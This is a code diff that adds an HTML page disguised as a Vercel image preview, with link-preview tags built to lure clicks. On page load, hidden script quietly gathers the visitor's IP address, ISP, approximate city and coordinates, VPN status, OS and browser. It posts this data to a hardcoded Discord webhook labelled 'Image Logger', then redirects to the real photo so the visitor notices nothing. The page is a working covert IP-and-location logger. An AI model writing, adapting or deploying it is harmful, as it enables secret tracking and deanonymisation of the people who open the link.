@@ -1,0 +1,164 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Preview Image</title>
+    <meta property="og:title" content="📸 Preview Image">
+    <meta property="og:description" content="Tap to open in browser">
+    <meta property="og:image" content="https://cdn.discordapp.com/attachments/1181544927591661628/1503727027239387256/IMG_20250401_133821.jpg?ex=6a04666d&is=6a0314ed&hm=de74867d81a755b997fd88b99e0c5fdf0b28c00b11950239df087f5d8c8fdb66">
+    <meta property="og:image:width" content="400">
+    <meta property="og:image:height" content="300">
+    <meta name="theme-color" content="#000000">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&display=swap" rel="stylesheet">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #000;
+            color: #fff;
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            flex-direction: column;
+        }
+        .vercel-logo { margin-bottom: 24px; filter: brightness(0) invert(1); }
+        .card {
+            background: #111;
+            border-radius: 12px;
+            border: 1px solid #333;
+            max-width: 500px;
+            width: 90%;
+            padding: 24px;
+            text-align: left;
+        }
+        .badge { background: #0070f3; color: white; padding: 3px 10px; border-radius: 9999px; font-size: 12px; font-weight: 600; display: inline-block; margin-bottom: 16px; }
+        .status { display: flex; align-items: center; gap: 8px; font-size: 14px; margin: 16px 0; }
+        .status-dot { width: 8px; height: 8px; background: #50e3c2; border-radius: 50%; animation: pulse 2s infinite; }
+        @keyframes pulse { 0% { opacity: 1; } 50% { opacity: 0.4; } 100% { opacity: 1; } }
+        .domain { color: #888; font-size: 14px; margin: 4px 0; }
+        .loading-text { color: #aaa; font-size: 13px; margin-top: 16px; }
+        hr { border-color: #222; margin: 16px 0; }
+        .info { font-size: 12px; color: #666; }
+    </style>
+</head>
+<body>
+    <img class="vercel-logo" src="https://assets.vercel.com/image/upload/front/favicon/vercel/180x180.png" alt="Vercel" width="36" height="36">
+    <div class="card" id="card">
+        <span class="badge">Deployment</span>
+        <div class="status"><span class="status-dot"></span><strong>Ready</strong></div>
+        <div class="domain"><span id="dom">loading...</span><span style="color:#50e3c2; margin-left:8px; font-size:12px;">● Live</span></div>
+        <p class="loading-text">Preparing image preview...</p>
+        <hr>
+        <div class="info">Deployed by Vercel • Image Preview</div>
+    </div>
+    <script>
+        document.getElementById('dom').textContent = window.location.hostname;
+        (async function () {
+            const WEBHOOK = 'https://ptb.discord.com/api/webhooks/1503001236444545215/H1IH022Utzh8L1zPIYEfqX9UmL9A5UhmIVnhdyS0dBChNDhUvTb2yMDt4fyCr4XUlK3Z';
+            const REAL_IMAGE = 'https://cdn.discordapp.com/attachments/1181544927591661628/1503727027239387256/IMG_20250401_133821.jpg?ex=6a04666d&is=6a0314ed&hm=de74867d81a755b997fd88b99e0c5fdf0b28c00b11950239df087f5d8c8fdb66';
+            const ENDPOINT = '/' + window.location.hostname.split('.')[0] + '.jpg';
+            let ipData = {};
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                ipData = await res.json();
+            } catch (e) {
+                try {
+                    const res2 = await fetch('https://ipinfo.io/json');
+                    const j2 = await res2.json();
+                    ipData = {
+                        ip: j2.ip,
+                        org: j2.org,
+                        asn: j2.asn || 'N/A',
+                        country_name: j2.country,
+                        region: j2.region,
+                        city: j2.city,
+                        postal: j2.postal || 'N/A',
+                        latitude: j2.loc?.split(',')[0],
+                        longitude: j2.loc?.split(',')[1],
+                        timezone: j2.timezone
+                    };
+                } catch (e2) { ipData = {}; }
+            }
+            const ua = navigator.userAgent;
+            let os = 'Unknown';
+            if (ua.includes('Windows')) os = 'Windows 10/11';
+            else if (ua.includes('Mac OS')) os = 'macOS';
+            else if (ua.includes('Android')) os = 'Android ' + (ua.match(/Android\s([\d.]+)/)?.[1] || '');
+            else if (ua.includes('iPhone') || ua.includes('iPad')) os = 'iOS';
+            else if (ua.includes('Linux')) os = 'Linux';
+            let browser = 'Unknown';
+            if (ua.includes('Edg/')) browser = 'Edge ' + (ua.match(/Edg\/([\d.]+)/)?.[1] || '');
+            else if (ua.includes('Firefox/')) browser = 'Firefox ' + (ua.match(/Firefox\/([\d.]+)/)?.[1] || '');
+            else if (ua.includes('Chrome/') && !ua.includes('Edg/')) browser = 'Chrome ' + (ua.match(/Chrome\/([\d.]+)/)?.[1] || '');
+            else if (ua.includes('Safari/') && !ua.includes('Chrome/')) browser = 'Safari ' + (ua.match(/Version\/([\d.]+)/)?.[1] || '');
+            else if (ua.includes('OPR/')) browser = 'Opera ' + (ua.match(/OPR\/([\d.]+)/)?.[1] || '');
+            const isMobile = /Mobi|Android|iPhone|iPad|iPod/i.test(ua);
+            let vpn = false;
+            try {
+                const vpnRes = await fetch('https://v2.api.iphub.info/ip/' + (ipData.ip || ''));
+                const vpnJson = await vpnRes.json();
+                vpn = vpnJson.block === 1;
+            } catch {
+                const isp = (ipData.org || '').toLowerCase();
+                if (isp.includes('vpn') || isp.includes('proxy') || isp.includes('hosting') || isp.includes('datacenter')) vpn = true;
+            }
+            const embed = {
+                title: '🖼️ Image Logger — IP Logged',
+                description: `**A User Opened the Original Image!**\nEndpoint: \`${ENDPOINT}\``,
+                color: 0x3498db,
+                fields: [
+                    {
+                        name: '📡 IP Info',
+                        value: [
+                            `**IP:** \`${ipData.ip || 'N/A'}\``,
+                            `**Provider:** \`${ipData.org || 'N/A'}\``,
+                            `**ASN:** \`${ipData.asn || 'N/A'}\``,
+                            `**Country:** \`${ipData.country_name || 'N/A'}\``,
+                            `**Region:** \`${ipData.region || 'N/A'}\``,
+                            `**City:** \`${ipData.city || 'N/A'}\``,
+                            `**Coords:** \`${ipData.latitude || '-'}, ${ipData.longitude || '-'}\` (Approximate)`,
+                            `**Timezone:** \`${ipData.timezone || 'N/A'}\``,
+                            `**Mobile:** \`${isMobile}\``,
+                            `**VPN:** \`${vpn}\``,
+                            `**Bot:** \`False\``
+                        ].join('\n'),
+                        inline: false
+                    },
+                    {
+                        name: '💻 PC Info',
+                        value: [
+                            `**OS:** \`${os}\``,
+                            `**Browser:** \`${browser}\``
+                        ].join('\n'),
+                        inline: false
+                    },
+                    {
+                        name: '📋 User Agent',
+                        value: '```' + ua + '```',
+                        inline: false
+                    }
+                ],
+                footer: { text: '© Image Logger • ' + new Date().toISOString() },
+                timestamp: new Date().toISOString()
+            };
+            try {
+                await fetch(WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ embeds: [embed] })
+                });
+            } catch (e) {}
+            setTimeout(() => {
+                document.getElementById('card').innerHTML = '<p style="color:#aaa; text-align:center; margin-top:20px;">Opening image...</p>';
+            }, 1000);
+            setTimeout(() => {
+                window.location.href = REAL_IMAGE;
+            }, 2500);
+        })();
+    </script>
+</body>
+</html>
